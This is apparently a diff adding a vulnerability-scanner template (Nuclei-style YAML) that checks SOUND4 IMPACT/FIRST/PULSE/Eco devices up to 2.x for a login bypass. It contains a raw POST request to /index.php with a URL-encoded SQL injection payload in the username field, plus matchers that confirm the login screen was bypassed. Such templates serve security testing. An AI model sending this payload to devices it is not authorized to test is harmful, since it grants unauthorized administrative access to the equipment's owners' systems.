@@ -1,0 +1,29 @@
+id: sound4-impact-auth-bypass
+info:
+  name: SOUND4 IMPACT/FIRST/PULSE/Eco <= 2.x - Authentication Bypass
+  severity: high
+  tags:
+  - sqli
+  - zeroscience
+  - sound4
+  - auth-bypass
+  - vuln
+requests:
+- raw:
+  - 'POST /index.php HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    username=%27%2Bjoxvy--%2Bz&password=ffesdf
+
+    '
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - status_code == 200
+    - contains_all(body, "Network Diagnostic:", "disconnect the user")
+    condition: and
